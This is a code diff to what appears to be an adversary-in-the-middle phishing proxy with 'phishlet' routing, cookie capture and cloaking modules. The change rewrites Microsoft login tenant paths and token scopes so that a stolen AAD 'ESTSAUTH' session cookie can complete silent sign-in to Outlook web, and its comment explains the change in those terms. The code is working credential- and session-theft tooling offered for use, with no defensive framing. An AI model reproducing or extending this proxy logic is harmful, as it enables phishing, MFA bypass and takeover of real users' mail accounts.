@@ -18,7 +18,7 @@ const tls = require('tls');
 const zlib = require('zlib');
 const { URL } = require('url');
 
-const { streamHtml, buildHostMap, mapHost, rewriteUrl, buildTextReplacer, rewriteRequestQuery, rewriteFormBody } = require('./rewrite');
+const { streamHtml, buildHostMap, mapHost, rewriteUrl, buildTextReplacer, rewriteRequestQuery, rewriteFormBody, rewriteAadScope } = require('./rewrite');
 const { rewriteSetCookieList, JarStore, parseCookieHeader } = require('./cookies');
 const { runCapture, runCookieCapture, isAuthRequest, safeJson } = require('./capture');
 const { Cloak } = require('./cloak');
@@ -811,6 +811,18 @@ class ProxyServer {
     const origHost = override || route.origHost;
 
     let targetPath = rewriteRequestQuery(url, phishlet.hostMap);
+    // MSAL on the modern Outlook web hardcodes the MSA-only `consumers` tenant
+    // and an MSA resource scope. For a work/school account `consumers` 302s to
+    // login.live.com, which does not honour the captured AAD `ESTSAUTH`, the
+    // silent auth fails and Outlook bounces to the marketing page. `common`
+    // serves both account types and the same cookie mints a code there. The MSA
+    // scope must move to its AAD equivalent at the same time (AADSTS500015 on a
+    // work tenant), and the code/token legs must agree, so swap both here (query)
+    // and again on the urlencoded token body in `forward`.
+    if (isAadHost(origHost)) {
+      if (/^\/consumers\//.test(targetPath)) targetPath = `/common/${targetPath.slice('/consumers/'.length)}`;
+      targetPath = rewriteAadScope(targetPath);
+    }
     const onlyPath = url === '/' || url === '';
     if (onlyPath && route.landing) targetPath = route.landing;
 
@@ -1216,7 +1228,8 @@ class ProxyServer {
       let outBody = body;
       const reqCt = String(req.headers['content-type'] || '').toLowerCase();
       if (body.length && reqCt.includes('application/x-www-form-urlencoded')) {
-        const rewritten = rewriteFormBody(bodyText, phishlet.hostMap);
+        let rewritten = rewriteFormBody(bodyText, phishlet.hostMap);
+        if (isAadHost(origHost)) rewritten = rewriteAadScope(rewritten);
         if (rewritten !== bodyText) outBody = Buffer.from(rewritten, 'utf8');
       }
       const upstreamHeaders = this.buildUpstreamHeaders(req, phishlet, origHost, outBody.length);
